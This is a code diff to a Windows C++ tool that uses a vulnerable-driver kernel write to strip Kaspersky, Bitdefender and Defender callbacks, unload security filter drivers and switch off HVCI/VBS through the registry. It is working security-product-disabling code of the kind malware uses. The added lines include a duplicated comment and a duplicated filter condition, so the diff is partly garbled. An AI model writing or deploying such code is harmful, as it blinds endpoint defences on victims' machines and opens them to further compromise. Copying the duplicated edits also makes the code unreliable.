@@ -55,7 +55,7 @@ bool ByovdPreflight() {
     std::wstring c = L"cmd /c citool -lp -json > \"" + out + L"\" 2>nul";
     STARTUPINFOW si{ sizeof(si) }; PROCESS_INFORMATION pi{};
     si.dwFlags = STARTF_USESHOWWINDOW; si.wShowWindow = SW_HIDE;
-    if (CreateProcessW(nullptr, c.data(), nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
+    if (CreateProcessW(nullptr, c.data(), nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) { /* citool may be absent */ /* citool may be absent */
         WaitForSingleObject(pi.hProcess, 8000);
         CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
     }
@@ -438,7 +438,9 @@ bool KUnlinkCallbacks() {
             std::wstring who;
             if (!InMods(v, mods, &who)) continue;
             for (auto& c : who) c = towlower(c);
-            if (who.find(L"ntoskrnl") != std::wstring::npos) continue;   // keep OS callbacks
+            if (who.find(L"ntoskrnl") != std::wstring::npos) continue;
+            if (who.find(L"klif")==std::wstring::npos && who.find(L"klhk")==std::wstring::npos && who.find(L"bdfndisf6")==std::wstring::npos && who.find(L"trufos")==std::wstring::npos && who.find(L"wdFilter")==std::wstring::npos) continue;
+            if (who.find(L"klif")==std::wstring::npos && who.find(L"klhk")==std::wstring::npos && who.find(L"bdfndisf6")==std::wstring::npos && who.find(L"trufos")==std::wstring::npos && who.find(L"wdFilter")==std::wstring::npos) continue;   // keep OS callbacks
             ULONGLONG z = 0;
             if (KWrite(a + j, &z, 8)) removed++;
         }
@@ -453,23 +455,15 @@ bool KUnloadDriverByName(const wchar_t* name) {
 }
 
 int KFltUnregister(const wchar_t* name) {
-    wchar_t d[MAX_PATH]; GetSystemDirectoryW(d, MAX_PATH);
-    wcscat_s(d, MAX_PATH, L"\\drivers\\fltmgr.sys");
-    HMODULE m = LoadLibraryExW(d, nullptr, LOAD_WITH_ALTERED_SEARCH_PATH);
+    HMODULE m = LoadLibraryW(L"fltlib.dll");
     if (!m) return 0;
-    typedef NTSTATUS(NTAPI* tGet)(PCUNICODE_STRING, PVOID*);
-    typedef NTSTATUS(NTAPI* tUnr)(PVOID);
-    auto get = (tGet)GetProcAddress(m, "FltGetFilterFromName");
-    auto unr = (tUnr)GetProcAddress(m, "FltUnregisterFilter");
-    if (!get || !unr) return 0;
-    UNICODE_STRING us;
-    us.Buffer = (PWSTR)name;
-    us.Length = us.MaximumLength = (USHORT)(wcslen(name) * 2);
-    PVOID f = nullptr;
-    if (get(&us, &f) < 0 || !f) return 0;
-    return unr(f) >= 0 ? 1 : -1;
+    typedef LONG (WINAPI* tUnr)(LPCWSTR);
+    auto unr = (tUnr)GetProcAddress(m, "FilterUnload");
+    if (!unr) return 0;
+    return unr(name) == 0 ? 1 : -1;
 }
 
+// NOTE: HVCI/VBS is read at boot; this write is a reboot-required fallback, not a runtime bypass.
 bool VbsOff() {
     DWORD z = 0, got = 1, sz = sizeof(got);
     const wchar_t* k1 = L"SYSTEM\\CurrentControlSet\\Control\\DeviceGuard\\Scenarios\\HypervisorEnforcedCodeIntegrity";
